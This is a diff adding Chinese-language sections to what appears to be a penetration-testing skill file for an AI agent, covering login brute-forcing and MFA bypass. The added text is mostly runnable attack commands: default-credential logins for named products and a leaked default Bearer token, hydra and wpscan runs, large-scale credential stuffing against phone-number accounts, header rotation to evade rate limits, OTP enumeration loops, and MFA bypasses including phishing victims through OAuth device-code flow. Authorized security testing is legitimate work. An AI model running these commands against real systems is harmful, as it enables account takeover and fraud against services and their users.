@@ -11,6 +11,9 @@ absorbed:
   - admin-credential-hunt（默认口令与短字典段）
   - 默认口令表
   - hashcat 模式表
+  - auth-agent
+  - hunt-brute-force
+  - hunt-mfa-bypass
 version: 1.0.0
 ---
 
@@ -130,6 +133,116 @@ export KRB5CCNAME=/tmp/<USER>.ccache && impacket-smbclient -k -no-pass <TARGET>.
 ```
 
 判据：`STATUS_LOGON_FAILURE` = 凭据不对；`STATUS_ACCESS_DENIED` = 凭据对、权限不够（记 `confirmed` 的凭据，权限另算）。
+
+### 补充：auth-agent 的可执行细节
+
+**预算与早停（把「试多少发」变成硬数字，别靠感觉）**
+
+| 项 | 上限 | 说明 |
+|---|---|---|
+| 单入口总尝试 | ≤120 次 | 未明确授权更多时按这个封顶 |
+| 产品默认凭据 | ≤10 次 | 有验证码时也先打这 10 组高价值组合 |
+| 动态衍生口令 | 高置信关键词 ≤15 条 / 低置信 ≤5 条 | 禁止对关键词做笛卡尔积 |
+| Top-100 弱口令 | 用剩余预算截断 | 不要求全遍历 |
+
+- **早停判断（进第二阶段前先做）**：若既无登录口、也无注册/找回/验证码/刷新令牌/注销/OAuth-OIDC-SAML 流程，记「未发现可验证认证攻击面」后停，不去盲试普通业务接口。
+- 用户名候选顺序：产品默认用户名 → 页面/JS/API 响应暴露的测试账号 → 通用表 `admin/administrator/root/test/user/guest`；先跑 5 发以内探限流/锁定/验证码/枚举的**触发条件与绑定键**，再决定要不要继续。
+- 口令优先级固定：产品默认凭据 → 动态衍生（域名/公司名/后台标题/版本衍生）→ Top-100 → 停。
+- 成功判定禁止只看状态码：要「登录后 Cookie/Token + 跳转到已认证页 + 受保护资源可读」三者之一；只缺限流/锁定/验证码而没登进去，记「认证保护机制缺陷」，不得写成账户接管。
+- 只发现缺限流 ≠ 弱口令；验证码字段存在 ≠ 真校验（传空 `captcha` 仍进凭据判定）。
+- **2026 新增认证面（传统字典打不到，另有专卡）**：Passkey/WebAuthn——HiPass CTAP 劫持、Chrome CVE-2026-13029 UAF、enrollment 阶段 XSS 改绑凭据；撞密码之前先看注册/绑定流程是不是比密码弱。
+
+### 补充：auth-brute 的可执行细节
+
+**产品指纹对应登录端点（同一个 admin:admin，路径/content-type 全不同，猜错就是全假阴性）**
+
+```bash
+# ThinkPHP / FastAdmin：JSON 接口 + XHR 头
+curl -sk "https://<TARGET>/admin/login" -X POST -H 'Content-Type: application/json' \
+  -H 'X-Requested-With: XMLHttpRequest' -d '{"username":"admin","password":"admin123"}' | python3 -m json.tool
+# WordPress：先拿 testcookie，再看 Dashboard
+curl -sk "https://<TARGET>/wp-login.php" -c /tmp/wp.txt -X POST \
+  -d 'log=admin&pwd=admin123&wp-submit=Log+In&redirect_to=%2Fwp-admin%2F&testcookie=1' \
+  -H 'Cookie: wordpress_test_cookie=WP+Cookie+check' -L | grep -iE 'Dashboard|incorrect|错误'
+wpscan --url "https://<TARGET>" --usernames admin,administrator --passwords /tmp/short.txt --max-threads 3 --request-timeout 15
+# 芋道 yudao：admin-api 前缀；另试 Bearer test1（历史默认票）
+curl -sk "https://<TARGET>/admin-api/system/auth/login" -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"admin123","captchaVerification":""}'
+curl -sk "https://<TARGET>/admin-api/system/user/page" -H 'Authorization: Bearer test1'
+# GVA gin-vue-admin：/api/base/login，默认 admin:Admin@123456 / Admin@123 / 123456
+curl -sk "https://<TARGET>/api/base/login" -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"Admin@123456","captcha":"","captchaId":""}'
+# Laravel / epay 模板：必须先取 csrf-token，否则永远验证失败
+CSRF=$(curl -sk "https://<TARGET>/admin/" | grep -o 'csrf-token" content="[^"]*"' | cut -d'"' -f3)
+curl -sk "https://<TARGET>/admin/auth/login" -X POST -H 'Content-Type: application/json' \
+  -H "X-CSRF-TOKEN: $CSRF" -H "Referer: https://<TARGET>/admin/" -d '{"username":"admin","password":"admin123","enc":0}'
+# hydra 打 JSON 接口（注意 -t 1 -w 5，避免锁号）
+hydra -l admin -P /tmp/short.txt <TARGET_IP> https-post-form \
+  '/api/login:{"username":"^USER^","password":"^PASS^"}:F=error' -t 1 -w 5 -f
+```
+
+**锁号特征串（命中即停，不要 sleep 等解锁）**：ThinkPHP `你还可以尝试N次`/`已被锁定`/`暂时禁止`；FastAdmin `账号或密码错误，请重试` + 计数；WordPress `ERROR: Too many failed login attempts`；GVA `{"code":7,"msg":"验证码错误"}`（验证码挂在密码之前 ⇒ 密码还没被校验）。
+
+**撞库密码构造（账号即手机号时命中率最高的一档）**：手机号后 6 位 > 后 4 位×2 > 账号后 8 位 > 通用弱口令（`123456`/`888888`/`123123`/`666666`/`a123456`/`123456a`/`Aa123456`）；每账号 8–15 组即可，实测命中密码绝大多数就是 `123456`。
+
+**长跑必备（几千个账号的撞库）**：`brute_progress.json` 记 `{done:["acc|pwd"], hits:[]}`，启动先 `loadProgress` 过滤已测；命中实时落 `hits.json`；外层 python wrapper 检测 done 标记，node 崩了 5 s 后重起。
+
+**易踩坑**：① 失败过多时服务端回 `9999/系统繁忙`——跳过该账号剩余组合，别硬刚；② 登录后先查自己自证 IDOR 基线，再判别人（`101/105` 之类返回才是归属校验存在）；③ 排行榜 type=1 上榜 ≠ 真代理，`isAgent` 要登录确认；④ 错误码能区分账号存在（`rc=11` 密码错 vs `rc=1` 账号不存在）= 用户枚举已成立；⑤ 批量扫接口时别碰 `LOGON_EXIT`（scmd=11），一测就退会话，后续全 alloc failed。
+
+### 补充：hunt-brute-force 的可执行细节
+
+**限流必须分四态，只查 429 会漏判**
+
+| 态 | 表现 | 可绕过 |
+|---|---|---|
+| 硬锁定 | N 次失败后账号禁用，**正确口令也失败** | 否（锁定本身可写 DoS） |
+| 软 IP 限速 | `429` / 延迟随源 IP 上升 | 是，换头/换出口 |
+| 验证码注入 | `200` 但 body 变成验证码页 | 看校验端点是否真在服务端 |
+| **静默影子限速** | 一律 `200/401`，但请求被**丢弃** | 这就是陷阱：正确值也不再通过 |
+
+```bash
+# 影子限速 seed 测试：把真实 OTP 放在第 500 个位置；到 500 就不通过了 = 有限速（不是"无限流"）
+KNOWN_GOOD="<当前真实OTP>"
+for n in $(seq 0 600); do
+  CODE=$([ "$n" = "500" ] && echo "$KNOWN_GOOD" || printf "%06d" "$n")
+  curl -s -o /tmp/b -w "$n %{http_code} %{time_total} %{size_download}\n" -X POST "https://<TARGET>/api/verify-otp" \
+    -H 'Content-Type: application/json' -H "Cookie: $SESSION" -d "{\"otp\":\"$CODE\"}"
+done   # 三列一起看：status / time_total 上升 / body 体积变化 且 status 不变 = 影子限速
+```
+
+- **可达性才是影响，101 发只是必要条件**：`10^6 / 实测 req/s`（50 req/s ≈ 5.5 h 最坏、2.8 h 期望）；若码每 T 秒轮换，真实上界是 `req/s × T`，只有接近 10^6 才可爆。报告写这段数学，别真打满第三方。
+- **枚举三通道一起测**：字符串/状态码 diff + **中位数时间差**（各 30 次取 median，valid 常 ~180 ms vs invalid ~40 ms）+ 找回密码/注册接口文案（`sent/exist/taken/not found`）。单次请求的差异是噪声。
+- **IP 轮换绕过**：逐请求换 `X-Forwarded-For` / `X-Real-IP` / `X-Originating-IP` / `X-Client-IP` / `X-Remote-IP` / `X-Forwarded` / `Forwarded-For` / `CF-Connecting-IP` / `True-Client-IP`（也试逗号串与真 IP 前置/后置）；**证明方式是关掉轮换后 429 重现**，差值才是证据。
+- **token 熵要量不要看**：`ent tokens.txt` 或 python 算 bits/char；hex/base64 先 `xxd -r -p` 看有无时间戳/计数器；`sort -n | awk 'NR>1{print $1-prev}'` 常量差 = 计数器型；<64 有效位（Burp Sequencer）即算发现。
+- **ReDoS 与限流无关但常同批测**：`a…a!` 递增 5/10/15/20/25/30 字符看 `time_total`，**每 +5 字符延迟翻倍**才算，且要用同长度良性串做对照排除「就是慢」。
+- ffuf 纪律：`-mc all -ac`（只用 `-mc 200` 会把 429/验证码整批过滤掉，看不到限速）+ `-rate 50`/`-p 0.1` 抖动；`seq -f "%06g" 0 100` 是 101 个值（含 0 与 100），不是 100。
+
+### 补充：hunt-mfa-bypass 的可执行细节
+
+密码对了卡在第二因子时，**不要再加大字典**，按这 11 条顺序打：
+
+1. **敏感端点不强制 MFA**：改密码/改邮箱/换绑手机接口直接调，不带 OTP 也回 200 = 缺少 step-up。
+2. **跳步（最常见）**：拿到 password 步之后的 pre-MFA cookie，直接访问 `/dashboard`——中间件常只护 `/mfa` 没护业务路由。
+   ```bash
+   curl -s -b "session=PRE_MFA_SESSION" "https://<TARGET>/dashboard"
+   ```
+3. **OTP 复用**：登录→用 `123456` 成功→登出→再登→同一码再试；通过 = 永不作废。
+4. **响应篡改**：错码时把 `{"success":false}` 改成 `true`（或 401→200），服务端若随后续走 = 纯前端校验。
+5. **无频率限制**：`seq -w 000000 999999` 全空间可达（`-t 5` 慢打，`-fc 400,429`）。
+6. **校验竞态**：同一 OTP 并发 ≥30 发（HTTP/2 单包，Turbo Intruder `concurrentConnections=1`）命中 TOCTOU；**2–5 发几乎总是顺序解决，会假阴性**；判定 = >1 个 success（或 1 success + N 个 already-used），且事后重放该码应失败。
+7. **备用码枚举**：纯数字 8 位 = 1 亿（5K req/s 数小时）；`XXXX-XXXX` 连字符会缩空间；看是 per-IP 还是 per-code 限速，用完是否作废（不作废 = 一码通吃所有账号）。
+8. **设备信任升级**：设备 A 完成 MFA 拿到 remember-device cookie，换 IP/UA 复用，不再要求 MFA = 信任未绑定设备。
+9. **设备码流程（RFC 8628）天然无 MFA 挑战**：`curl -s https://<TARGET>/.well-known/oauth-authorization-server | jq .device_authorization_endpoint`，存在则 `devicecode` → 骗受害者输 user_code → 轮询 `token` 端点拿 access+refresh。
+10. **SSO 层绕过**：IdP 只验密码就签断言，SP 不检查 `AuthnContextClassRef` / OIDC `amr` 是否含 `mfa` ⇒ 直接放行。
+11. **生物特征重放**：抓 `biometric_verified:true` 响应或签名断言，5 分钟后换会话重放，仍通过 = 无 nonce/时间戳/设备绑定。
+
+```bash
+# 每个状态迁移后审 JWT：缺 mfa claim / amr 无 mfa / auth_time 过旧 都是发现
+for t in $(cat tokens.txt); do echo "$t" | cut -d. -f2 | base64 -d 2>/dev/null | jq '.amr,.acr,.mfa,.auth_time'; done
+```
+
+- 认证流程要按状态迁移拆开看：`POST /api/login`（发 pre-MFA cookie）→ `GET /mfa/challenge` → `POST /api/mfa/verify`（发正式票）→ `GET /dashboard` → `POST /api/change-password`；逐段问「能不能跳过中间那步」「同一 payload 能不能用两次」「并发下是否幂等」。
+- 判据：单点绕过（仍需密码）= High；配合密码 oracle 或 cookie 窃取 = Critical；`/api/me` 回吐明文 `backup_codes` 这类是信息泄露升链，按 ATO 记。**新增 MFA 设备时不要求重新认证，本身就是一条发现**，不要写成"MFA 正常"。
 
 ## 四、升级路径
 
